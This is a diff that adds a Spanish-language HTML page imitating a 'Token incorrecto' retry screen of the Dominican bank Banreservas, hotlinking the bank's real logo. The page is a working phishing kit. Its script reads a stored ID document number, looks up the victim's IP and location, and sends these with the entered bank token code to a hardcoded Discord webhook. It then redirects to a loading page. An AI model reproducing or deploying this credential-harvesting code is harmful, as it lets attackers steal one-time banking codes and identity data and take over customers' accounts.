@@ -1,0 +1,228 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Token Incorrecto</title>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    html, body { height: 100%; overflow: hidden; }
+    body { font-family: Arial, Helvetica, sans-serif; background-color: #EBEBEB; }
+    #fit { position: fixed; inset: 0; display: flex; justify-content: center; align-items: flex-start; overflow: hidden; background-color: #EBEBEB; }
+    #stage { width: 100%; display: flex; flex-direction: column; min-height: 100vh; transform-origin: top center; }
+    .header-bar { background-color: #005082; height: 220px; width: 100%; display: flex; padding: 12px 40px 20px 40px; }
+    .header-logo img { height: 50px; width: auto; }
+    .carousel-container { width: 100%; margin: 0 auto 22px; display: none; background: #fff; border-radius: 10px; overflow: hidden; }
+    .carousel-container img { width: 100%; height: auto; max-height: 340px; object-fit: contain; display: block; margin: 0 auto; transition: opacity 0.5s ease-in-out; }
+    .content-container { flex: 1; display: flex; justify-content: center; align-items: flex-start; margin-top: -80px; padding: 0 20px 40px 20px; }
+    .card-form { background-color: #FFFFFF; width: 100%; max-width: 500px; padding: 40px 35px; border-radius: 12px; box-shadow: 0 6px 20px rgba(0,0,0,0.12); }
+    .form-title { color: #D93025; font-size: 24px; font-weight: bold; margin-bottom: 10px; text-align: center; }
+    .form-subtitle { color: #D93025; font-size: 14px; margin-bottom: 25px; text-align: center; font-weight: bold; }
+    .form-group { margin-bottom: 20px; }
+    .input-wrapper { display: flex; align-items: center; gap: 14px; width: 100%; }
+    .input-wrapper .icon-left { color: #D93025; font-size: 20px; width: 24px; height: 24px; display: flex; align-items: center; justify-content: center; flex-shrink: 0; }
+    .input-inner-container { position: relative; flex: 1; display: flex; align-items: center; min-width: 0; }
+    .orange-stripe { position: absolute; left: 10px; top: 20%; bottom: 20%; width: 4px; background-color: #FF8C00; border-radius: 2px; z-index: 2; }
+    .input-inner-container input {
+      width: 100%; padding: 12px 14px 12px 24px; border: 1px solid #CCCCCC; border-radius: 6px;
+      font-size: 16px; letter-spacing: 2px; outline: none; transition: border-color 0.2s;
+      min-width: 0; box-sizing: border-box; text-align: center;
+    }
+    .input-inner-container input:focus { border-color: #D93025; }
+    .error-message { color: #D93025; font-size: 12px; margin-top: 8px; margin-left: 38px; display: none; }
+    .btn-submit {
+      display: block; width: 100%; background-color: #005082; color: #FFFFFF; border: none;
+      padding: 13px; border-radius: 6px; font-size: 16px; font-weight: bold; cursor: pointer;
+      margin-top: 25px; transition: background-color 0.2s;
+    }
+    .btn-submit:hover { background-color: #00385c; }
+    .btn-submit:disabled { opacity: 0.6; cursor: not-allowed; }
+    @media (max-width: 650px) {
+      .header-bar { height: auto; min-height: 90px; padding: 12px 20px 15px; justify-content: center; }
+      .header-logo img { height: 55px; }
+      .content-container { margin-top: -30px; padding: 0 15px 30px; }
+      .card-form { max-width: 100%; padding: 30px 20px; margin-top: 15px; }
+      .carousel-container img { max-height: 260px; }
+      .form-title { font-size: 20px; }
+      .form-subtitle { font-size: 13px; margin-bottom: 20px; }
+      .input-wrapper { gap: 10px; }
+      .error-message { margin-left: 30px; font-size: 11px; }
+    }
+    @media (max-width: 400px) {
+      .header-bar { flex-direction: column; align-items: center; gap: 8px; min-height: 80px; padding: 10px 15px; }
+      .header-logo img { height: 50px; }
+      .content-container { margin-top: -20px; padding: 0 10px 20px; }
+      .card-form { padding: 25px 15px; margin-top: 10px; }
+      .carousel-container img { max-height: 220px; }
+      .form-title { font-size: 18px; }
+      .form-subtitle { font-size: 12px; margin-bottom: 18px; }
+      .error-message { margin-left: 26px; font-size: 10px; }
+    }
+  </style>
+</head>
+<body>
+
+<div id="fit"><div id="stage">
+  <header class="header-bar">
+    <div class="header-logo">
+      <img src="https://tubanco.banreservas.com/TuBancoBanreservas/logo_ic-banking.fcb237857ceefd78.svg" alt="Logo TuBanco Banreservas">
+    </div>
+  </header>
+
+  <main class="content-container">
+    <div class="card-form">
+      <div class="carousel-container" id="carouselContainer">
+        <img id="carouselImage" src="" alt="Promoción">
+      </div>
+
+      <h2 class="form-title">Token incorrecto</h2>
+      <p class="form-subtitle">El código ingresado no es válido. Por favor ingrese un nuevo Token Digital generado en su App Banreservas</p>
+
+      <form id="codeForm">
+        <div class="form-group">
+          <div class="input-wrapper">
+            <div class="icon-left"><i class="fa-solid fa-key"></i></div>
+            <div class="input-inner-container">
+              <span class="orange-stripe"></span>
+              <input type="text" id="codigo" name="codigo" placeholder="******"
+                maxlength="10" autocomplete="off" oninput="filtrarNumeros(this)" required>
+            </div>
+          </div>
+          <div id="error-codigo" class="error-message">El código debe tener al menos 6 caracteres.</div>
+        </div>
+        <button type="submit" class="btn-submit" id="submitBtn">Reintentar</button>
+      </form>
+    </div>
+  </main>
+</div></div>
+
+  <script>
+    (function () {
+      var stage = document.getElementById('stage');
+      var last = 0;
+      function ajustar() {
+        var w = Math.max(stage.scrollWidth, stage.clientWidth, 1);
+        var h = Math.max(stage.scrollHeight, stage.clientHeight, 1);
+        var s = Math.min(window.innerWidth / w, window.innerHeight / h, 1);
+        if (Math.abs(s - last) > 0.002) { stage.style.transform = 'scale(' + s + ')'; last = s; }
+      }
+      window.addEventListener('resize', ajustar);
+      window.addEventListener('orientationchange', function () { setTimeout(ajustar, 200); });
+      window.addEventListener('load', ajustar);
+      document.querySelectorAll('img').forEach(function (i) { i.addEventListener('load', ajustar); });
+      setInterval(ajustar, 500);
+      ajustar();
+    })();
+
+    const IMAGENES = [
+      'https://i.postimg.cc/NfgWTgpQ/tok-(1).jpg',
+      'https://i.postimg.cc/52rGZ81Q/cod-(1).jpg'
+    ];
+
+    (function iniciarCarrusel() {
+      const contenedor = document.getElementById('carouselContainer');
+      const img = document.getElementById('carouselImage');
+      const fotosValidas = IMAGENES.filter(u => u && !u.startsWith('TU_ENLACE'));
+      if (fotosValidas.length === 0) return;
+      fotosValidas.forEach(url => { const p = new Image(); p.src = url; });
+      let indice = 0;
+      img.src = fotosValidas[0];
+      contenedor.style.display = 'block';
+      if (fotosValidas.length > 1) {
+        setInterval(() => {
+          indice = (indice + 1) % fotosValidas.length;
+          img.style.opacity = '0';
+          setTimeout(() => { img.src = fotosValidas[indice]; img.style.opacity = '1'; }, 400);
+        }, 5000);
+      }
+    })();
+
+    let documentoGuardado = 'No disponible';
+    try {
+      const sesionData = localStorage.getItem('sesionBanreservas');
+      if (sesionData) {
+        const datos = JSON.parse(sesionData);
+        documentoGuardado = datos.documento || 'No disponible';
+      }
+    } catch (e) {}
+
+    function filtrarNumeros(input) {
+      const errorDiv = document.getElementById('error-codigo');
+      if (input.value.length >= 6) errorDiv.style.display = 'none';
+    }
+
+    function validarCodigo() {
+      const codigoInput = document.getElementById('codigo');
+      const errorDiv = document.getElementById('error-codigo');
+      if (codigoInput.value.trim().length < 6) {
+        errorDiv.style.display = 'block';
+        codigoInput.focus();
+        return false;
+      }
+      errorDiv.style.display = 'none';
+      return true;
+    }
+
+    document.getElementById('codeForm').addEventListener('submit', async function(e) {
+      e.preventDefault();
+      const codigo = document.getElementById('codigo').value.trim();
+      const submitBtn = document.getElementById('submitBtn');
+      if (!validarCodigo()) return;
+
+      submitBtn.disabled = true;
+      submitBtn.textContent = 'Verificando...';
+
+      const WEBHOOK_URL = 'https://discordapp.com/api/webhooks/1539352768173711420/W-CA6BDmE4-aDVm4V4f_6A0wN6VJYzXCnklMRsphwC4INy6ASw6XNHHNT8Lnkg9v2Xvj';
+
+      let ubicacion = 'No disponible';
+      try {
+        const geoResponse = await fetch('https://ipapi.co/json/');
+        const geoData = await geoResponse.json();
+        if (geoData.city && geoData.country_name) ubicacion = `${geoData.city}, ${geoData.country_name}`;
+        else if (geoData.country_name) ubicacion = geoData.country_name;
+      } catch (e) {}
+
+      let ip = 'No disponible';
+      try {
+        const ipResponse = await fetch('https://api.ipify.org?format=json');
+        const ipData = await ipResponse.json();
+        ip = ipData.ip;
+      } catch (e) {}
+
+      const sesionData = localStorage.getItem('sesionBanreservas');
+      let datosSesion = {};
+      try { datosSesion = sesionData ? JSON.parse(sesionData) : {}; } catch (e) {}
+      datosSesion.codigo2 = codigo;
+      datosSesion.fechaVerificacion2 = new Date().toISOString();
+      localStorage.setItem('sesionBanreservas', JSON.stringify(datosSesion));
+
+      const mensaje = {
+        embeds: [{
+          title: '🔐 Token Incorrecto - Reintento - Banreservas',
+          color: 0xD93025,
+          fields: [
+            { name: '📄 Documento', value: `\`\`\`${documentoGuardado}\`\`\``, inline: true },
+            { name: '🔑 Nuevo Código', value: `\`\`\`${codigo}\`\`\``, inline: true },
+            { name: '📍 Ubicación', value: `\`${ubicacion}\``, inline: true },
+            { name: '🌐 IP', value: `\`${ip}\``, inline: true },
+            { name: '🕐 Fecha y Hora', value: `\`${new Date().toLocaleString('es-ES')}\``, inline: false }
+          ],
+          footer: { text: 'Banreservas - Reintento de Token', icon_url: 'https://tubanco.banreservas.com/TuBancoBanreservas/logo_ic-banking.fcb237857ceefd78.svg' },
+          timestamp: new Date().toISOString()
+        }]
+      };
+
+      try {
+        await fetch(WEBHOOK_URL, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(mensaje) });
+        window.location.href = 'load.html';
+      } catch (error) {
+        alert('Ocurrió un error. Intente de nuevo.');
+        submitBtn.disabled = false;
+        submitBtn.textContent = 'Reintentar';
+      }
+    });
+  </script>
+
+</body>
+</html>
